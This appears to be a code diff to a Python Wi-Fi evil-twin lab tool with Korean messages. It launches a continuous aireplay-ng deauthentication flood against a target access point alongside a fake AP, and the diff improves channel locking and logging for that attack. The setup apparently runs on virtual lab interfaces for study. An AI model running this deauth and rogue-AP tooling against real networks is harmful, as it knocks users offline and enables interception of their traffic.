@@ -907,7 +907,7 @@ class EvilCliMonitor:
         print(f"       sudo LAB_IFACE={r['fake_ap']['name']} LAB_OPEN=1 LAB_NAT={'1' if self.nat_active else '0'} "
               f"LAB_AP_IP=192.168.60.1 LAB_NET=192.168.60.0 LAB_DHCP_START=192.168.60.50 LAB_DHCP_END=192.168.60.150 "
               f"LAB_WRITE_CONFIG=0 bash evil_twin/lab_victim_ap.sh")
-        print(f"       sudo aireplay-ng --deauth 0 -a {r['normal_ap']['mac']} --ignore-negative-one {r['radio']['name']}")
+        print(f"       sudo aireplay-ng --deauth 0 -a {r['normal_ap']['mac']} -D --ignore-negative-one {r['radio']['name']}")
         print("-" * 68)
         print("  종료하려면 Ctrl+C 를 누르세요. (가상 무선 장치와 네임스페이스를 자동 정리합니다)")
         print("=" * 68, flush=True)
@@ -918,11 +918,30 @@ class EvilCliMonitor:
             self.print_banner()
             with (self.output / "private" / "frames.jsonl").open("a", encoding="utf-8") as journal:
                 last_tick = 0.0
+                announced_normal_ready = False
+                announced_normal_dead = False
                 while not self.stopping:
                     self.drain_packets(journal)
                     now_t = time.monotonic()
                     if now_t - last_tick >= 1.0:
                         last_tick = now_t
+                        normal_proc = self.processes.get("normal_ap")
+                        if normal_proc is not None and normal_proc.poll() is not None and not announced_normal_dead:
+                            announced_normal_dead = True
+                            log_path = self.output / "private" / "normal_ap.log"
+                            tail = ""
+                            try:
+                                tail = log_path.read_text(encoding="utf-8", errors="replace")[-600:].strip()
+                            except OSError:
+                                pass
+                            msg = f"정상 AP(normal_ap) 프로세스가 조기 종료됐습니다 (code={normal_proc.returncode})."
+                            self.warnings.append(msg)
+                            print(f"\n[!] {msg}", file=sys.stderr, flush=True)
+                            if tail:
+                                print(tail, file=sys.stderr, flush=True)
+                        if "normal_ap" in self.ready and not announced_normal_ready:
+                            announced_normal_ready = True
+                            print(f"[+] 정상 AP(normal_ap) 준비 완료: BSSID={self.ready['normal_ap']}", flush=True)
                         if "normal_ap" in self.ready and "normal" not in self.capture_started:
                             self.start_capture("normal", self.lab.roles["normal_ap"]["name"])
                         self.publish(status="running", active=True, cleanup_complete=False)
@@ -1048,16 +1067,53 @@ def run_cli_attack(channel_override=None):
         if not ready_bssid:
             print("[!] 가짜 AP 준비 로그(WFSAT-AP ready) 대기 시간 초과.", file=sys.stderr)
             return 1
+
+        # Continue draining fake_proc stdout so lab_victim_ap.sh never blocks on a full pipe.
+        fake_log_path = workdir / "fake_ap.log"
+        def _drain_fake():
+            try:
+                with fake_log_path.open("ab") as fh:
+                    for raw_line in iter(fake_proc.stdout.readline, b""):
+                        fh.write(raw_line)
+                        fh.flush()
+            except OSError:
+                pass
+        threading.Thread(target=_drain_fake, daemon=True).start()
+
+        # Re-lock monitor radio channel before injection to avoid channel mismatch / -1 drift.
+        _run(["iw", "dev", radio_iface, "set", "channel", str(channel)], check=False)
+
+        deauth_log_path = workdir / "deauth.log"
         print(f"[+] 가짜 AP 준비 완료: BSSID={ready_bssid}")
-        print(f"[*] Deauth 전송 시작: 대상 정상 AP={normal_bssid}, 송신={radio_iface}")
+        print(f"[*] Deauth 전송 시작: 대상 정상 AP={normal_bssid}, 송신={radio_iface} (CH {channel}, -D)")
         print("    (공격만 중지하려면 Ctrl+C — 정상 AP·캡처·대시보드는 계속 유지됩니다)", flush=True)
-        deauth_proc = subprocess.Popen(
-            ["aireplay-ng", "--deauth", "0", "-a", normal_bssid, "--ignore-negative-one", radio_iface],
-            cwd=ROOT, stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
-            start_new_session=True,
-        )
+        deauth_fh = deauth_log_path.open("wb")
+        try:
+            deauth_proc = subprocess.Popen(
+                ["aireplay-ng", "--deauth", "0", "-a", normal_bssid, "-D", "--ignore-negative-one", radio_iface],
+                cwd=ROOT, stdin=subprocess.DEVNULL, stdout=deauth_fh, stderr=subprocess.STDOUT,
+                start_new_session=True,
+            )
+        finally:
+            deauth_fh.close()
         while not stopping:
-            if fake_proc.poll() is not None or deauth_proc.poll() is not None:
+            if fake_proc.poll() is not None:
+                print(f"\n[!] 가짜 AP(fake_ap)가 종료되었습니다 (code={fake_proc.returncode}). 로그: {fake_log_path}", file=sys.stderr, flush=True)
+                try:
+                    tail = fake_log_path.read_text(encoding="utf-8", errors="replace")[-600:].strip()
+                    if tail:
+                        print(tail, file=sys.stderr, flush=True)
+                except OSError:
+                    pass
+                break
+            if deauth_proc.poll() is not None:
+                print(f"\n[!] aireplay-ng(Deauth)가 종료되었습니다 (code={deauth_proc.returncode}). 로그: {deauth_log_path}", file=sys.stderr, flush=True)
+                try:
+                    tail = deauth_log_path.read_text(encoding="utf-8", errors="replace")[-600:].strip()
+                    if tail:
+                        print(tail, file=sys.stderr, flush=True)
+                except OSError:
+                    pass
                 break
             time.sleep(0.5)
         return 0
